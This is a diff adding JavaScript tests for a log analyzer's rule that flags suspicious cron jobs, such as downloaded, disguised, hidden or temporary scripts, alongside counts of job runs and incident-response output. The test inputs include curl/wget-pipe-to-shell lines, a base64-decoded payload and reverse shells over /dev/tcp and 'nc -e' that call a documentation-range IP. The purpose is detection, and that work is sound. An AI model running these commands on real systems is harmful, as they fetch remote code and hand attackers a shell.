@@ -1303,6 +1303,33 @@ test('planted key case: coming back from another address stays one story', () =>
   assert.ok(analyze(other.join('\n')).storylines.every(x => !x.also.length));
 });
 
+const cronLine = (cmd, { user = 'web', at = '10:00:01', host = 'srv-1' } = {}) => `2026-12-21T${at}+00:00 ${host} CRON[7]: (${user}) CMD (${cmd})`;
+test('timed jobs: downloaded, disguised, hidden and temporary scripts fire; everyday jobs do not', () => {
+  const hit = c => analyze(cronLine(c)).findings.find(f => f.rule.id === 'cron-job');
+  for (const [c, why] of [['curl -s http://203.0.113.9/u.sh | sh', /downloads a script/], ['wget -qO- http://203.0.113.9/x|/bin/bash >/dev/null 2>&1', /downloads a script/], ['bash -c "$(curl -fsSL http://203.0.113.9/x)"', /downloads a script/], ['(curl -s http://203.0.113.9/x || wget -q -O - http://203.0.113.9/x) | bash', /downloads a script/],
+    ['echo Y3VybA== | base64 -d | sh', /disguised/], ['/tmp/.x/upd', /temporary/], ['cd / && /dev/shm/kw -c 1', /temporary/], ['/home/web/.sysupd >/dev/null 2>&1', /hidden/], ['sh /usr/local/bin/.sync', /hidden/], ['bash -i >& /dev/tcp/203.0.113.9/443 0>&1', /remote shell/], ['nc -e /bin/sh 203.0.113.9 443', /remote shell/]]) assert.match(hit(c)?.summary || '', why, c);
+  for (const c of ['cd / && run-parts --report /etc/cron.hourly', 'curl -fsS https://status.example.com/ping']) assert.deepEqual(ids(analyze(cronLine(c, { user: 'root' }))), [], `${c} is not flagged at all`);
+  for (const c of ['cd / && run-parts --report /etc/cron.hourly', '"/root/.acme.sh"/acme.sh --cron --home "/root/.acme.sh"', '/home/web/.local/bin/report', 'curl -fsS https://status.example.com/ping', 'curl -s https://api.example.com/x | jq .id > /tmp/out.json', 'find /tmp -mtime +7 -delete', '/usr/bin/backup --out /tmp/backup.tgz', '. /home/web/.profile; /home/web/run.sh', '[ -x /etc/init.d/x ] && /usr/lib/x/clean', 'rsync -a /srv/ /backup/ | sh-log', 'nice -n 10 /opt/app/job', 'nc -zv 10.0.0.5 5432']) assert.equal(hit(c), undefined, c);
+  assert.equal(hit('nc -e /bin/sh 203.0.113.9 443').severity, 4);
+  assert.ok(!ids(analyze(cronLine('/tmp/.x/upd'))).includes('risky-sudo'), 'one job, one finding');
+});
+test('timed jobs: counts runs, says how often, and includes who changed the list before them', () => {
+  const edit = (user, at) => `2026-12-21T${at}+00:00 srv-1 crontab[5]: (${user}) REPLACE (${user})`, runs = ['10:00:01', '10:05:01', '10:10:02'].map(at => cronLine('/tmp/x', { at }));
+  const f = analyze([edit('web', '09:58:00'), edit('kim', '09:59:00'), ...runs, edit('web', '11:00:00')].join('\n')).findings.find(x => x.rule.id === 'cron-job');
+  assert.deepEqual(f.evidence.map(e => e.n), [1, 3, 4, 5]); assert.match(f.summary, /It ran 3 times, every 5 min\./);
+  const two = analyze([runs[0], runs[1]].join('\n')).findings.find(x => x.rule.id === 'cron-job'); assert.match(two.summary, /It ran 2 times\.$/, 'two runs are not a pattern');
+  const listed = analyze('2026-12-21T10:00:00+00:00 srv-1 crontab[5]: (root) LIST (web)'); assert.equal(listed.unparsed.length + listed.findings.length, 0);
+});
+test('timed job case: the job is part of the break-in, with a step to remove it', () => {
+  const c = caseOf('cron'), [s] = c.storylines, a = shortAnswer(c);
+  assert.equal(c.unparsed.length, 0); assert.equal(a.level, 'high'); assert.equal(s.src, '203.0.113.118');
+  assert.deepEqual(s.findings.map(f => f.rule.id).filter(id => id === 'cron-job'), ['cron-job']);
+  assert.ok(!c.findings.some(f => ['omar', 'root', 'backup'].includes(f.key)), 'normal jobs and the admin are harmless');
+  assert.match(narrate(s).map(p => p.text).join(' '), /was set up for webshop, every 15 min/);
+  assert.equal(responsePlan(s).find(p => /timed job/.test(p.text)).commands[0].text, 'sudo crontab -l -u webshop');
+  assert.ok(attackPath(s).some(x => x.items.some(i => i.did.some(d => d.text === 'Timed job added'))));
+});
+
 test('copy inspected lines sends exact text to clipboard only and handles blocked access', async () => {
   const raw = '  2026-12-23 <tag>&"\' log ⛔  ';
   const received = [];
